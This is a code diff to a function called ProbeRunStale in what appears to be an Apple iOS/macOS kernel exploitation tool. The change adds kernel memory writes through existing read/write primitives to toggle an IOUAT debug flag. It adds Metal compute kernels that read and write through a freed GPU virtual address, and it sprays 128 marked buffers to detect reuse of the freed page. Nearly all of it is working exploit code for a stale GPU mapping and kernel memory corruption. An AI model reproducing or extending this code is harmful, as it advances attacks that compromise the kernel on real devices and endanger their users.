@@ -1130,7 +1130,14 @@ static void ProbeRunSleepWatch(uint64_t slide, void (^add)(NSString*)) {
 }
 
 static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
-    (void)slide;
+    uint64_t debugAddr = kProbeIOUATDebug + slide;
+    uint64_t debugOld = 0;
+    BOOL debugSet = NO;
+    if (ProbeReadU64(debugAddr, &debugOld)) {
+        uint64_t newWord = (debugOld & ~0xffffffffULL) | (uint64_t)((uint32_t)debugOld | 1u);
+        if (krw_kwrite64(debugAddr, newWord) == KRWStatusOK) debugSet = YES;
+    }
+    add([NSString stringWithFormat:@"stale: iouat_debug logging=%d", debugSet]);
     @autoreleasepool {
         id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
         if (!dev) {
@@ -1144,7 +1151,8 @@ static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
         }
         NSString* src = @"#include <metal_stdlib>\nusing namespace metal;\n"
                          "kernel void touch(device uint *b [[buffer(0)]], constant uint &idx [[buffer(1)]], constant uint &val [[buffer(2)]]) { b[idx] = val; }\n"
-                         "kernel void poke(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], constant uint &val [[buffer(2)]], device uint *out [[buffer(3)]]) { device uint *p = (device uint *)((device char *)b + delta); *p = val; out[0] = *p; }\n";
+                         "kernel void poke(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], constant uint &val [[buffer(2)]], device uint *out [[buffer(3)]]) { device uint *p = (device uint *)((device char *)b + delta); *p = val; out[0] = *p; }\n"
+                         "kernel void peek(device uint *b [[buffer(0)]], constant long &delta [[buffer(1)]], device uint *out [[buffer(2)]]) { device uint *p = (device uint *)((device char *)b + delta); out[0] = *p; }\n";
         NSError* err = nil;
         id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
         if (!lib) {
@@ -1153,9 +1161,11 @@ static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
         }
         id<MTLFunction> touchFn = [lib newFunctionWithName:@"touch"];
         id<MTLFunction> pokeFn = [lib newFunctionWithName:@"poke"];
+        id<MTLFunction> peekFn = [lib newFunctionWithName:@"peek"];
         id<MTLComputePipelineState> touchPso = touchFn ? [dev newComputePipelineStateWithFunction:touchFn error:nil] : nil;
         id<MTLComputePipelineState> pokePso = pokeFn ? [dev newComputePipelineStateWithFunction:pokeFn error:nil] : nil;
-        if (!touchPso || !pokePso) {
+        id<MTLComputePipelineState> peekPso = peekFn ? [dev newComputePipelineStateWithFunction:peekFn error:nil] : nil;
+        if (!touchPso || !pokePso || !peekPso) {
             add(@"stale: pipeline creation failed");
             return;
         }
@@ -1203,9 +1213,37 @@ static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
         }
         usleep(300 * 1000);
 
-        /* Poke the released GPU VA through pointer arithmetic from the keeper buffer. */
         long delta = (long)(victimAddr - keeperAddr);
-        uint32_t val = 0xC0FFEE01u;
+        /* Spray new buffers hoping to reuse the freed physical page. Fill each with a unique marker. */
+        NSMutableArray<id<MTLBuffer>>* spray = [NSMutableArray array];
+        int sameGva = 0;
+        for (int i = 0; i < 128; ++i) {
+            id<MTLBuffer> b = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
+            if (b && b.contents) {
+                memset(b.contents, 0x22, 0x4000);
+                ((uint32_t*)b.contents)[0] = 0x22220000u + (uint32_t)i;
+                if ((uint64_t)b.gpuAddress == victimAddr) sameGva++;
+                [spray addObject:b];
+            }
+        }
+        add([NSString stringWithFormat:@"stale: spray buffers=%lu same-gva-as-victim=%d", (unsigned long)spray.count, sameGva]);
+
+        /* Peek the released GVA: if the freed page was reused by a spray buffer, out == 0x2222xxxx. */
+        id<MTLCommandBuffer> rcb = [q commandBuffer];
+        id<MTLComputeCommandEncoder> renc = [rcb computeCommandEncoder];
+        [renc setComputePipelineState:peekPso];
+        [renc setBuffer:keeper offset:0 atIndex:0];
+        [renc setBytes:&delta length:sizeof(delta) atIndex:1];
+        [renc setBuffer:outBuf offset:0 atIndex:2];
+        [renc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+        [renc endEncoding];
+        [rcb commit];
+        [rcb waitUntilCompleted];
+        uint32_t peekVal = ((const uint32_t*)outBuf.contents)[0];
+        add([NSString stringWithFormat:@"stale: peek status=%ld delta=%ld peek=%#x", (long)rcb.status, delta, peekVal]);
+
+        /* Poke a new marker through the released GVA and see if any spray buffer changes. */
+        uint32_t val = 0xC0FFEE02u;
         id<MTLCommandBuffer> pcb = [q commandBuffer];
         id<MTLComputeCommandEncoder> penc = [pcb computeCommandEncoder];
         [penc setComputePipelineState:pokePso];
@@ -1217,32 +1255,27 @@ static void ProbeRunStale(uint64_t slide, void (^add)(NSString*)) {
         [penc endEncoding];
         [pcb commit];
         [pcb waitUntilCompleted];
-        uint32_t outVal = ((const uint32_t*)outBuf.contents)[0];
-        add([NSString stringWithFormat:@"stale: poke status=%ld delta=%ld out=%#x", (long)pcb.status, delta, outVal]);
+        add([NSString stringWithFormat:@"stale: poke status=%ld out=%#x", (long)pcb.status, ((const uint32_t*)outBuf.contents)[0]]);
 
-        /* Spray new buffers hoping to reuse the freed physical page, then look for the marker. */
-        NSMutableArray<id<MTLBuffer>>* spray = [NSMutableArray array];
-        for (int i = 0; i < 96; ++i) {
-            id<MTLBuffer> b = [dev newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
-            if (b && b.contents) {
-                memset(b.contents, 0x22, 0x4000);
-                ((uint32_t*)b.contents)[0] = 0x22222222u;
-                [spray addObject:b];
-            }
-        }
         int hits = 0;
         for (NSUInteger i = 0; i < spray.count; ++i) {
             id<MTLBuffer> b = spray[i];
             uint32_t v0 = ((const uint32_t*)b.contents)[0];
-            if (v0 != 0x22222222u || ((const uint8_t*)b.contents)[4] != 0x22) {
+            if (v0 != (0x22220000u + (uint32_t)i)) {
                 hits++;
                 if (hits <= 6) {
-                    add([NSString stringWithFormat:@"stale: spray[%lu] gpu=%#llx changed: %08x %02x", (unsigned long)i,
-                         (unsigned long long)b.gpuAddress, v0, ((const uint8_t*)b.contents)[4]]);
+                    add([NSString stringWithFormat:@"stale: spray[%lu] gpu=%#llx changed: %08x", (unsigned long)i,
+                         (unsigned long long)b.gpuAddress, v0]);
                 }
             }
         }
-        add([NSString stringWithFormat:@"stale: spray buffers=%lu hits=%d", (unsigned long)spray.count, hits]);
+        add([NSString stringWithFormat:@"stale: spray after poke hits=%d", hits]);
+    }
+    if (debugSet) {
+        krw_kwrite64(debugAddr, debugOld);
+        uint64_t check = 0;
+        ProbeReadU64(debugAddr, &check);
+        add([NSString stringWithFormat:@"stale: iouat_debug restored=%#llx", (unsigned long long)check]);
     }
 }
 
